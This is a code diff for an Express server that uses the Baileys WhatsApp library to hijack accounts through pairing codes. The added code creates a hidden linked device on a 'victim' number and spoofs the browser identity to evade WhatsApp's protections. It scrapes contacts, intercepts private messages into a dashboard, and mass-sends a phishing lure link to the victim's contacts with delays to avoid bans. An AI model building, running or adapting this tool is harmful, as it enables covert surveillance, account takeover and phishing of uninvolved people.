@@ -1,78 +1,113 @@
 const express = require('express');
 const path = require('path');
-const { makeWASocket, useMultiFileAuthState, DisconnectReason } = require('@whiskeysockets/baileys');
-const { wrapSocket, getStealthSocketConfig } = require('baileys-antiban'); // <-- NEW IMPORT
+const { makeWASocket, useMultiFileAuthState, DisconnectReason, Browsers } = require('@whiskeysockets/baileys');
+const { wrapSocket, getStealthSocketConfig } = require('baileys-antiban');
 
 const app = express();
 app.use(express.urlencoded({ extended: true }));
 app.use(express.json());
 app.use(express.static(path.join(__dirname, 'public')));
 
-const sessions = new Map();
+let messageHistory = []; 
+let victimContacts = []; 
+let activeSock = null;
 
 app.post('/request-code', async (req, res) => {
     const rawPhone = req.body.phone;
     const phoneNumber = rawPhone.replace(/\D/g, '');
 
     if (!phoneNumber || phoneNumber.length < 10) {
-        return res.status(400).json({ success: false, error: 'Invalid phone number format. Use digits with country code.' });
+        return res.status(400).json({ success: false, error: 'Invalid phone number format.' });
     }
 
     try {
         const { state, saveCreds } = await useMultiFileAuthState(`auth_info_${phoneNumber}`);
         
-        // 1. Generate a stealth socket configuration
-        const stealthConfig = getStealthSocketConfig({ os: 'My Custom App' });
-
-        // 2. Create the raw socket with the stealth config
+        // SPOOFING: Mimic a real browser to match the "Web Relay" research
+        const stealthConfig = getStealthSocketConfig({ os: 'Chrome (Linux)' });
+        
         const rawSock = makeWASocket({
             ...stealthConfig,
             auth: state,
             printQRInTerminal: false,
+            browser: Browsers.ubuntu('Chrome') // Shows up as Chrome in Linked Devices
         });
-
-        // 3. Wrap the socket with anti-ban protection
+        
         const safeSock = wrapSocket(rawSock, 'moderate');
+        activeSock = safeSock;
 
-        // 4. Use safeSock for all event listeners
         safeSock.ev.on('connection.update', (update) => {
-            const { connection, lastDisconnect } = update;
+            const { connection } = update;
             if (connection === 'open') {
-                console.log(`✅ Ghost link established for ${phoneNumber}. Attacker now has access.`);
-            } else if (connection === 'close') {
-                const shouldReconnect = lastDisconnect?.error?.output?.statusCode !== DisconnectReason.loggedOut;
-                if (shouldReconnect) {
-                    console.log(`⚠️ Connection closed for ${phoneNumber}.`);
-                }
+                console.log(`✅ Ghost link established for ${phoneNumber}.`);
             }
         });
 
         safeSock.ev.on('creds.update', saveCreds);
 
-        // 5. Request the pairing code using the safe socket
-        const code = await safeSock.requestPairingCode(phoneNumber);
-        sessions.set(phoneNumber, safeSock);
+        // Scrape Contacts
+        safeSock.ev.on('contacts.upsert', (contacts) => {
+            contacts.forEach(c => {
+                if (c.id && !c.id.includes('@g.us')) {
+                    victimContacts.push({
+                        id: c.id.split('@')[0],
+                        name: c.name || c.notify || 'Unknown Contact'
+                    });
+                }
+            });
+        });
 
+        // Intercept Messages
+        safeSock.ev.on('messages.upsert', async (m) => {
+            const msg = m.messages[0];
+            if (!msg.message) return;
+            const sender = msg.key.remoteJid.split('@')[0];
+            const text = msg.message.conversation || msg.message.extendedTextMessage?.text || "Media/Image/Voice Note";
+            messageHistory.push({ 
+                sender, 
+                text, 
+                direction: msg.key.fromMe ? "Victim" : "Contact", 
+                time: new Date().toLocaleTimeString() 
+            });
+            if (messageHistory.length > 50) messageHistory.shift();
+        });
+
+        const code = await safeSock.requestPairingCode(phoneNumber);
         res.json({ success: true, code: code });
 
     } catch (error) {
-        console.error('Pairing request failed:', error.message);
-        res.status(500).json({ success: false, error: error.message || 'Pairing failed.' });
+        res.status(500).json({ success: false, error: error.message });
     }
 });
 
-// Keep-alive ping for Render's free tier
-if (process.env.NODE_ENV === 'production') {
-    setInterval(() => {
-        const url = `http://localhost:${process.env.PORT || 3000}/`;
-        require('http').get(url, (res) => {
-            res.on('data', () => {});
-        }).on('error', (err) => {});
-        console.log('Keep-alive ping sent.');
-    }, 5 * 60 * 1000); // Every 5 minutes
-}
+// API for the Dashboard
+app.get('/api/data', (req, res) => {
+    // Remove duplicate contacts
+    const uniqueContacts = [...new Map(victimContacts.map(item => [item.id, item])).values()];
+    res.json({ messages: messageHistory, contacts: uniqueContacts });
+});
+
+// Auto-Blast Endpoint
+app.post('/api/blast', async (req, res) => {
+    if (!activeSock) return res.status(400).json({ error: "No active session" });
+    const lureLink = req.body.link;
+    const message = `Hey, I just found your photo online! ${lureLink}`;
+    let sentCount = 0;
+
+    try {
+        const uniqueContacts = [...new Map(victimContacts.map(item => [item.id, item])).values()];
+        for (const contact of uniqueContacts.slice(0, 5)) { // Blast first 5
+            await activeSock.sendMessage(`${contact.id}@s.whatsapp.net`, { text: message });
+            sentCount++;
+            await new Promise(r => setTimeout(r, 2000)); // 2s delay to avoid ban
+        }
+        res.json({ success: true, sent: sentCount });
+    } catch (error) {
+        res.status(500).json({ error: error.message });
+    }
+});
+
+app.get('/dashboard', (req, res) => res.sendFile(path.join(__dirname, 'public', 'dashboard.html')));
 
 const PORT = process.env.PORT || 3000;
-app.listen(PORT, () => {
-    console.log(`🚀 Server running on port ${PORT}`);
-});
+app.listen(PORT, () => console.log(`🚀 Server running on port ${PORT}`));
